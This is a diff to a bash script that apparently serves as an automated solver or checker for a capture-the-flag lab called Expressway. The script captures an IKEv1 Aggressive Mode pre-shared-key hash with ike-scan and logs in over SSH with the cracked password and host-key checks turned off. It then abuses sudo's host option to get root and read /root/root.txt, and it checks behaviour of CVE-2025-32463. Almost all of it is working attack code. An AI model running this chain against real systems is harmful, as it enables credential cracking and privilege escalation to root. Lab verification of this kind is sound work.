@@ -6,7 +6,7 @@ EXPECTED_PSK="${EXPECTED_IKE_PSK:?EXPECTED_IKE_PSK is required}"
 EXPECTED_USER="${EXPECTED_USER_FLAG:?EXPECTED_USER_FLAG is required}"
 EXPECTED_ROOT="${EXPECTED_ROOT_FLAG:?EXPECTED_ROOT_FLAG is required}"
 WORK="$(mktemp -d /tmp/expressway-player.XXXXXX)"
-SSH_OPTS=(-o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o PreferredAuthentications=password -o PubkeyAuthentication=no -o ConnectTimeout=5)
+SSH_OPTS=(-o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o PreferredAuthentications=password -o PubkeyAuthentication=no -o ConnectTimeout=5 -o LogLevel=ERROR)
 
 echo "[1/7] Capture the real IKEv1 Aggressive Mode exchange"
 ike-scan -A --retry=2 --timeout=2000 --pskcrack="$WORK/ike.hash" "$TARGET" | tee "$WORK/ike-scan.txt"
@@ -43,11 +43,25 @@ if sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" '/usr/bin/sudo -n /u
     echo "Unexpected: sudo without a host override succeeded"
     exit 1
 fi
-HOST_UID="$(sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" "/usr/bin/sudo -n -h $HOSTNAME_CLUE /usr/bin/id -u" 2>/dev/null)"
+set +e
+HOST_UID_OUTPUT="$(sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" "/usr/bin/sudo -h $HOSTNAME_CLUE -n /usr/bin/id -u" 2>&1)"
+HOST_UID_STATUS=$?
+set -e
+printf '%s\n' "sudo 1.9.13p3 host-command exit=$HOST_UID_STATUS output=$HOST_UID_OUTPUT"
+test "$HOST_UID_STATUS" = "0"
+HOST_UID="$(printf '%s\n' "$HOST_UID_OUTPUT" | tail -n 1)"
 test "$HOST_UID" = "0"
-LOCAL_HOST_UID="$(sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" "/usr/local/bin/sudo -n -h $HOSTNAME_CLUE /usr/bin/id -u" 2>/dev/null)"
+
+set +e
+LOCAL_HOST_UID_OUTPUT="$(sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" "/usr/local/bin/sudo -h $HOSTNAME_CLUE -n /usr/bin/id -u" 2>&1)"
+LOCAL_HOST_UID_STATUS=$?
+set -e
+printf '%s\n' "sudo 1.9.17 host-command exit=$LOCAL_HOST_UID_STATUS output=$LOCAL_HOST_UID_OUTPUT"
+test "$LOCAL_HOST_UID_STATUS" = "0"
+LOCAL_HOST_UID="$(printf '%s\n' "$LOCAL_HOST_UID_OUTPUT" | tail -n 1)"
 test "$LOCAL_HOST_UID" = "0"
-HOST_ROOT="$(sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" "/usr/bin/sudo -n -h $HOSTNAME_CLUE /bin/cat /root/root.txt" 2>/dev/null)"
+
+HOST_ROOT="$(sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" "/usr/bin/sudo -h $HOSTNAME_CLUE -n /bin/cat /root/root.txt" 2>/dev/null)"
 test "$HOST_ROOT" = "$EXPECTED_ROOT"
 
 echo "[7/7] Verify CVE-2025-32463 with sudo 1.9.17; 1.9.13p3 must remain unaffected"
